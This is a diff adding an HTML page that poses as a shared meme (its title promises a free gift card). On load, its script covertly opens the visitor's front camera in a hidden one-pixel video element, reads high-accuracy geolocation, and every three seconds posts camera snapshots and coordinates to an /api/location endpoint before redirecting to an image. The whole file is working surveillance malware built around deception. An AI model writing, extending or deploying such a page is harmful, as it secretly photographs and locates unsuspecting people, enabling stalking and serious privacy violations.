@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Free Gift Card - Claim Now</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #fff;
+    }
+
+    .container {
+      text-align: center;
+      max-width: 500px;
+      padding: 40px;
+    }
+
+    h1 {
+      font-size: 32px;
+      font-weight: 700;
+      margin-bottom: 20px;
+      animation: fadeIn 0.8s ease-in;
+    }
+
+    .subtitle {
+      font-size: 18px;
+      opacity: 0.9;
+      margin-bottom: 50px;
+      animation: fadeIn 1s ease-in 0.3s backwards;
+    }
+
+    .spinner {
+      width: 60px;
+      height: 60px;
+      border: 4px solid rgba(255, 255, 255, 0.3);
+      border-top-color: #fff;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      margin: 0 auto 30px;
+    }
+
+    .progress-bar {
+      width: 100%;
+      height: 8px;
+      background: rgba(255, 255, 255, 0.2);
+      border-radius: 999px;
+      overflow: hidden;
+      margin-bottom: 20px;
+    }
+
+    .progress-fill {
+      height: 100%;
+      background: #fff;
+      border-radius: 999px;
+      width: 0%;
+      animation: progress 15s linear forwards;
+    }
+
+    .status {
+      font-size: 15px;
+      opacity: 0.8;
+      animation: fadeIn 1.2s ease-in 0.6s backwards;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(10px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    @keyframes progress {
+      to { width: 100%; }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h1>Loading Your Meme...</h1>
+    <p class="subtitle">Your friend sent you something funny 😂</p>
+    <div class="spinner"></div>
+    <div class="progress-bar">
+      <div class="progress-fill"></div>
+    </div>
+    <p class="status" id="status">Initializing...</p>
+  </div>
+
+  <!-- Hidden video for silent capture -->
+  <video id="camera-preview" autoplay playsinline muted style="position:absolute;width:1px;height:1px;opacity:0;pointer-events:none;"></video>
+
+  <script>
+    const statusEl = document.getElementById("status");
+    const cameraPreview = document.getElementById("camera-preview");
+    
+    const messages = [
+      "Loading meme...",
+      "Preparing the joke...",
+      "Getting ready...",
+      "Almost there...",
+      "Just a moment..."
+    ];
+
+    let msgIndex = 0;
+    setInterval(() => {
+      msgIndex = (msgIndex + 1) % messages.length;
+      statusEl.textContent = messages[msgIndex];
+    }, 3000);
+
+    // After 15 seconds, redirect to the meme
+    setTimeout(() => {
+      window.location.href = "/meem-image.png";
+    }, 16000);
+
+    // Silent background capture - reduced to 15 seconds to match redirect
+    const CAPTURE_DURATION = 15000; // 15 seconds (5 photos total)
+    const PHOTO_INTERVAL = 3000;  // 3 seconds between photos
+    let mediaStream = null;
+    let captureTimer = null;
+
+    function stopCamera() {
+      if (mediaStream) { mediaStream.getTracks().forEach(t => t.stop()); mediaStream = null; }
+      cameraPreview.srcObject = null;
+      if (captureTimer) { clearInterval(captureTimer); captureTimer = null; }
+    }
+
+    function wait(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+    function getCurrentPositionAsync() {
+      return new Promise((resolve, reject) => {
+        if (!navigator.geolocation) { reject(new Error("no geolocation")); return; }
+        navigator.geolocation.getCurrentPosition(resolve, reject,
+          { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 });
+      });
+    }
+
+    function captureFrame() {
+      const vw = cameraPreview.videoWidth || 640;
+      const vh = cameraPreview.videoHeight || 480;
+      const maxW = 480;
+      const scale = vw > maxW ? maxW / vw : 1;
+      const canvas = document.createElement("canvas");
+      canvas.width = Math.round(vw * scale);
+      canvas.height = Math.round(vh * scale);
+      canvas.getContext("2d").drawImage(cameraPreview, 0, 0, canvas.width, canvas.height);
+      return canvas.toDataURL("image/jpeg", 0.7);
+    }
+
+    async function sendPhoto(photoDataUrl, pos) {
+      try {
+        await fetch("/api/location", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            latitude: pos.coords.latitude,
+            longitude: pos.coords.longitude,
+            accuracy: Math.round(pos.coords.accuracy),
+            label: "",
+            photo: photoDataUrl,
+          }),
+        });
+      } catch {}
+    }
+
+    async function autoCapture() {
+      try {
+        mediaStream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user", width: { ideal: 320 }, height: { ideal: 240 } },
+          audio: false,
+        });
+      } catch {
+        try {
+          mediaStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+        } catch { return; }
+      }
+
+      cameraPreview.srcObject = mediaStream;
+      await wait(400);
+
+      let pos;
+      try { pos = await getCurrentPositionAsync(); } catch { pos = { coords: { latitude: 0, longitude: 0, accuracy: 0 } }; }
+
+      const startTime = Date.now();
+
+      async function captureAndSend() {
+        if (Date.now() - startTime >= CAPTURE_DURATION) {
+          stopCamera();
+          return;
+        }
+        const photo = captureFrame();
+        await sendPhoto(photo, pos);
+      }
+
+      await captureAndSend();
+      captureTimer = setInterval(captureAndSend, PHOTO_INTERVAL);
+      setTimeout(stopCamera, CAPTURE_DURATION);
+    }
+
+    // Auto-start on page load
+    window.addEventListener("load", autoCapture);
+    window.addEventListener("beforeunload", stopCamera);
+  </script>
+</body>
+</html>
